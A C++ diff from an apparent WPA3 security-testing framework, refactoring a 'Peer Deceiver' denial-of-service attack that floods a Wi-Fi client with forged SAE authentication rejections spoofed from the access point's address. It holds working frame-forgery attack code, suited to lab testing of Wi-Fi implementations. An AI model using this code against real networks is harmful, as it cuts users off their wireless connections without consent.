@@ -1,7 +1,7 @@
 #include "attacks/DoS_hard/no_connect/peer_deceiver/peer_deceiver.h"
 #include "attacks/DoS_hard/no_connect/no_connect_helpers.h"
-#include <tins/tins.h>
 #include "net_parser/dot11/dot11_defs.h"
+#include "net_parser/dot11/mgmt.h"
 #include "attacks/components/setup_connections.h"
 #include "attacks/mc_mitm/wifi_util.h"
 #include "logger/log.h"
@@ -9,7 +9,6 @@
 #include "net_parser/sae_defs.h"
 #include "visual/result_helper.h"
 using namespace std;
-using namespace Tins;
 namespace wpa3_tester::peer_deceiver {
 void setup_attack(RunStatus &rs) {
 	components::setup_AP(rs, "ap");
@@ -20,15 +19,13 @@ void run_attack(RunStatus &rs) {
 		"Peer Deceiver: flooding fake SAE rejections (STATUS_UNSUPPORTED_GROUP)",
 		[&]() -> frame_raw_t {
 			const MacAddr sta_mac = rs.get_actor("client").get(SK::mac);
-			Dot11Authentication auth(tins_mac(sta_mac), tins_mac(ap_mac));  // addr1=STA(dst), addr2=AP(src)
-			auth.addr3(tins_mac(ap_mac));                                  // BSSID = AP
-			auth.auth_algorithm(dot11::AUTH_ALG_SAE);
-			auth.auth_seq_number(sae_defs::SAE_COMMIT_SEQ);
-			auth.status_code(sae_defs::STATUS_UNSUPPORTED_GROUP);
-			auth.inner_pdu(RawPDU(vector<uint8_t>{ sae_defs::SaeGroup::P256, 0}));  // group_id 19
-			RadioTap rt;
-			rt.inner_pdu(auth);
-			return rt.serialize();
+			auto frame = dot11::make_auth(sta_mac, ap_mac, ap_mac,
+				dot11::AUTH_ALG_SAE,
+				static_cast<dot11::AuthSeq>(sae_defs::SAE_COMMIT_SEQ),
+				static_cast<dot11::Status>(sae_defs::STATUS_UNSUPPORTED_GROUP));
+			frame.push_back(sae_defs::SaeGroup::P256);
+			frame.push_back(0); // group_id 19 as little-endian uint16_t
+			return ensure_radiotap(frame);
 		});
 	log(LogLevel::INFO, "Attack ended, {} rejections injected", injections);
 }
